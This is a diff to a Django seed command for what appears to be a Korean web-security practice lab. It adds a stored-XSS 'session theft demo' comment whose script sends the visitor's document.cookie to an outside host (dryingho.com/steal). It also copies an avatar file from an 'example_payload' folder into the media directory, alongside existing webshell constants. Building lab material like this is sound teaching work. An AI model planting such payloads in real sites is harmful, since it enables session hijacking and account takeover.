@@ -50,6 +50,18 @@ FAILED_XSS_COMMENT = "&lt;scirpt&gt;alert(&#39;xss&#39;)&lt;/script&gt;"
 WEBSHELL_NAME = "webshell.cgi"
 WEBSHELL_URL = "/media/avatars/" + WEBSHELL_NAME
 
+# 세션 탈취 데모 댓글(저장형 XSS) — 초기화해도 유지
+SESSION_THEFT_AUTHOR = "임*훈"
+SESSION_THEFT_IP = "192.168.13.5"
+SESSION_THEFT_BODY = (
+    "<script>new Image().src='https://dryingho.com/steal?c='"
+    "+encodeURIComponent(document.cookie);</script>\n"
+    "<h1> 역시 알파메일 오주성 </h1>"
+)
+
+# 운영자 프로필 아바타(시드) — 초기화해도 유지
+AVATAR_SEED_FILE = "seed_avatar.jpg"
+
 
 class Command(BaseCommand):
     help = "실습 초기 데이터를 만든다 (여러 번 실행해도 안전)"
@@ -69,6 +81,16 @@ class Command(BaseCommand):
             profile.display_name = "오주성"
             profile.bio = "백엔드/보안에 관심 많은 대학생 개발자입니다."
             profile.save()
+
+        # 프로필 아바타 시드 (초기화해도 유지)
+        av_src = os.path.join(str(settings.BASE_DIR), "example_payload", AVATAR_SEED_FILE)
+        if os.path.exists(av_src):
+            av_dir = os.path.join(str(settings.MEDIA_ROOT), "avatars")
+            os.makedirs(av_dir, exist_ok=True)
+            shutil.copyfile(av_src, os.path.join(av_dir, AVATAR_SEED_FILE))
+            if str(profile.avatar) != "avatars/" + AVATAR_SEED_FILE:
+                profile.avatar = "avatars/" + AVATAR_SEED_FILE
+                profile.save()
 
         # 2) 프로젝트
         order = 0
@@ -99,6 +121,12 @@ class Command(BaseCommand):
         Comment.objects.get_or_create(
             post=notice, body=FAILED_XSS_COMMENT,
             defaults={"author_name": "guest", "ip_address": "203.0.113.7"},
+        )
+
+        # 세션 탈취 데모 댓글 (초기화해도 유지)
+        Comment.objects.get_or_create(
+            post=notice, author_name=SESSION_THEFT_AUTHOR, body=SESSION_THEFT_BODY,
+            defaults={"ip_address": SESSION_THEFT_IP},
         )
         Post.objects.get_or_create(
             title=MOCK_TITLE,
